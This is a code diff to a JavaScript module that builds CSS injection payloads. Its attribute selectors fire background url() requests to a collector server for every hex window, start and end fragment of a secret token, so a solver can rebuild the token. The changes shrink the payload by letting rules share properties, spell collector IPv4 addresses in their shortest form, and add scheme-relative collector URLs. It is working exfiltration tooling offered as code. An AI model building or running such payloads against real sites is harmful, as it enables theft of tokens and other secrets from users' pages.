@@ -4,8 +4,9 @@
 // For every possible hex window of `windowSize` chars, one rule fires a request
 // if the attribute contains it. Two smaller rule sets leak the first and last
 // ANCHOR_LENGTH chars of the token so the solver knows where it starts and
-// ends. Each rule sets its own custom property to a url(), and a single
-// `background` lists them all, so every matching rule becomes one request:
+// ends. Each rule sets a custom property to a url(), and a single `background`
+// lists them all, so every matching rule becomes one request (except where
+// windows share a property: see WINDOW_SHARE):
 //
 //   GET /abcd    the attribute contains "abcd"
 //   GET /s/ab    the token starts with "ab"
@@ -36,6 +37,15 @@
   };
   const ANCHOR_LENGTH = 2;
   const MAX_LAYERS_PER_BOX = 25000;
+  // Listing a property costs 11 bytes, so targeted 4-char hex windows that
+  // differ only within a block of 4 last chars (abc0-abc3) share one. If a
+  // value contains two of them only the last rule's is requested, which the
+  // solver allows for (maskedWindows). That is rare enough among 16^4 windows
+  // not to affect accuracy up to 64 chars. It does for longer tokens, with
+  // 3-char and non-hex windows, and in blind mode, where the token's length
+  // isn't known either.
+  const WINDOW_SHARE = 4;
+  const MAX_SHARED_LENGTH = 64;
   const PSEUDO_BOXES = ['::before', '::after'];
   const NAME_CHARS = 'abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789_';
 
@@ -63,12 +73,25 @@
     return ident.length < quoted.length ? (ident === '-' ? '\\-' : ident) : quoted;
   }
 
+  // The shortest spelling of an IPv4 address. The last part may cover several
+  // bytes: 10.0.0.5 is also 10.5, and 192.168.1.10 is 3232235786.
+  function shortIPv4(host) {
+    const [a, b, c, d] = new URL(`http://${host}`).hostname.split('.').map(Number);
+    const low = c * 256 + d;
+    return [`${a}.${b}.${c}.${d}`, `${a}.${b}.${low}`, `${a}.${b * 65536 + low}`,
+      `${a * 16777216 + b * 65536 + low}`].reduce((best, s) => (s.length < best.length ? s : best));
+  }
+
   function collectorURL(server) {
-    // Keep the abbreviation literal: URL serialization expands it to 127.0.0.1.
+    // Keep the abbreviation literal: URL serialization expands it again.
     // Keep localhost: it can resolve to IPv6 and is a different origin for
     // CSP. HTTPS names must remain intact for certificate validation too.
-    return server.replace(/^http:\/\/127\.0\.0\.1(?=[:/]|$)/i, 'http://127.1');
+    return server.replace(/^(http:\/\/)(\d{1,3}(?:\.\d+){1,3})(?=[:/]|$)/i, (_, scheme, host) => scheme + shortIPv4(host));
   }
+
+  // The collector without its scheme, which the page's own then replaces. Only
+  // for pages served over the same scheme as the collector.
+  const schemeRelative = server => collectorURL(server).replace(/^https?:/i, '');
 
   function backgroundList(props) {
     // Matching values carry their own commas. Missing props contribute no layer.
@@ -94,6 +117,24 @@
     const { windows } = charsetOf(charset);
     return windows.includes(Number(size)) ? Number(size) : windows[0];
   };
+  // How many windows share each property in the targeted payload for a config.
+  const windowShare = ({ charset, windowSize, tokenLength = 0 }) =>
+    (charsetName(charset) === 'hex' && windowSizeFor(charset, windowSize) === 4 &&
+      tokenLength <= MAX_SHARED_LENGTH ? WINDOW_SHARE : 1);
+  // The windows that may be in the value without having been requested, because
+  // a later one in the same block was.
+  function maskedWindows(chunks, cs, share) {
+    const leaked = new Set(chunks);
+    const out = new Set();
+    for (const w of leaked) {
+      const last = cs.fold.indexOf(w.slice(-1));
+      for (let i = last - (last % share); i < last; i++) {
+        const masked = w.slice(0, -1) + cs.fold[i];
+        if (!leaked.has(masked)) out.add(masked);
+      }
+    }
+    return out;
+  }
   // Every char a token in this charset can contain.
   const alphabetOf = cs => (cs.cased ? cs.fold + UPPER : cs.fold);
   const isLetter = c => (c >= 'a' && c <= 'z') || (c >= 'A' && c <= 'Z');
@@ -147,7 +188,7 @@
     return `[${attr}${op}${v}${ci ? (v.startsWith('"') ? 'i' : ' i') : ''}]`;
   }
 
-  // How many probe rules (and layers) generateCSS emits.
+  // How many probe rules generateCSS emits.
   function ruleCount(cfg) {
     const cs = charsetOf(cfg.charset);
     const k = windowSizeFor(cfg.charset, cfg.windowSize);
@@ -186,11 +227,11 @@
       else rule('*=', startContext + a, 's-', 's/', a);
     }
     let n = 0;
-    for (const w of allWindows(cs.fold, windowSize)) {
-      const prop = shortName(n++);
-      rule('*=', w, prop, '', w);
-      layers.push(prop);
-    }
+    const share = windowShare(cfg);
+    allWindows(cs.fold, windowSize).forEach((w, i) => {
+      if (i % share === 0) layers.push(shortName(n++));
+      rule('*=', w, layers[layers.length - 1], '', w);
+    });
     // Case pairs are matched case-sensitively (the HTML default for href,
     // value, content and data-* attributes).
     for (const p of caseBigrams(cs)) {
@@ -225,8 +266,8 @@
 
   const api = {
     HEX, CHARSETS, ANCHOR_LENGTH, MAX_LAYERS_PER_BOX, PSEUDO_BOXES,
-    shortName, attributeValue, attributeTest, collectorURL, backgroundList, allHex, allWindows,
-    charsetOf, charsetName, windowSizeFor, alphabetOf, isLetter, caseBigrams, caseBigramCount, foldWindows, caseBigramsIn,
+    shortName, attributeValue, attributeTest, collectorURL, schemeRelative, backgroundList, allHex, allWindows,
+    charsetOf, charsetName, windowSizeFor, windowShare, maskedWindows, alphabetOf, isLetter, caseBigrams, caseBigramCount, foldWindows, caseBigramsIn,
     pathChunk, ruleCount, generateCSS,
   };
   if (typeof module !== 'undefined' && module.exports) module.exports = api;
